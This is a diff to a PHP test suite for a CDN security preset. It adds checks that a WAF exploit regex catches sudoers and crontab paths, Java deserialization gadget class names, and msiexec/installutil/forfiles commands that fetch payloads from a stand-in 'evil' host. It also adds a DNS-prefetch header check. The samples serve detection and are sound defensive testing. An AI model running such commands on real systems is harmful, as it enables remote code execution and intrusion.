@@ -1313,6 +1313,17 @@ ext_check('CDN 漏洞利用规则同步覆盖 BCEL ClassLoader 与 PowerShell �
 	&& preg_match($cdnExploitRe, 'powershell -w hidden -nop') === 1
 	&& preg_match($cdnExploitRe, 'pwsh -windowstyle hidden -nop') === 1
 	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖 /etc/sudoers/crontab、Java 链类与 msiexec/installutil/forfiles',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, '/etc/sudoers') === 1
+	&& preg_match($cdnExploitRe, '/etc/crontab') === 1
+	&& preg_match($cdnExploitRe, 'AnnotationInvocationHandler') === 1
+	&& preg_match($cdnExploitRe, 'TiedMapEntry') === 1
+	&& preg_match($cdnExploitRe, 'MethodClosure') === 1
+	&& preg_match($cdnExploitRe, 'msiexec /i http://evil/a.msi') === 1
+	&& preg_match($cdnExploitRe, 'installutil http://evil/a.exe') === 1
+	&& preg_match($cdnExploitRe, 'forfiles /p c:\\ /c calc') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$respMount = null;
 	$respTable = false;
 	foreach ($GLOBALS['ext_edge_calls'] as $call) {
@@ -1400,6 +1411,12 @@ ext_check('CDN 全局响应链补充 Cross-Origin-Opener-Policy 隔离跨源窗�
 	&& $edgeHardChain['models']['mark_add_header#coop']['attr'] === 'Cross-Origin-Opener-Policy'
 	&& $edgeHardChain['models']['mark_add_header#coop']['val'] === 'same-origin-allow-popups'
 	&& intval($edgeHardChain['models']['mark_add_header#coop']['force']) === 0);
+ext_check('CDN 全局响应链补充 X-DNS-Prefetch-Control: off 降低 DNS 预取泄露',
+	is_array($edgeHardChain)
+	&& isset($edgeHardChain['models']['mark_add_header#dnsprefetch'])
+	&& $edgeHardChain['models']['mark_add_header#dnsprefetch']['attr'] === 'X-DNS-Prefetch-Control'
+	&& $edgeHardChain['models']['mark_add_header#dnsprefetch']['val'] === 'off'
+	&& intval($edgeHardChain['models']['mark_add_header#dnsprefetch']['force']) === 0);
 	ext_check('CDN 边缘预设写入版本标记用于后续升级迁移',
 		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v1']));
 	$cdnFpMeta = method_exists($cdn, 'rulesMetaName') ? strval($cdn->rulesMetaName()) : '';
@@ -1644,7 +1661,8 @@ ext_check('安全页文案说明 X-Forwarded-Path/X-Real-IP/X-Forwarded-Server �
 	&& strpos($tpl, 'X-Client-IP') !== false
 	&& strpos($tpl, 'zsh_history') !== false
 	&& strpos($tpl, 'X-Original-Path') !== false
-	&& strpos($tpl, 'BCEL') !== false);
+	&& strpos($tpl, 'BCEL') !== false
+	&& strpos($tpl, 'sudoers') !== false);
 $bindApi = (string) @file_get_contents($web . '/framework/api/bind.api.php');
 ext_check('BIND 生成器接入预设渲染与在线应用（含校验/重载）',
 	strpos($bindApi, 'public function renderNamedConf') !== false
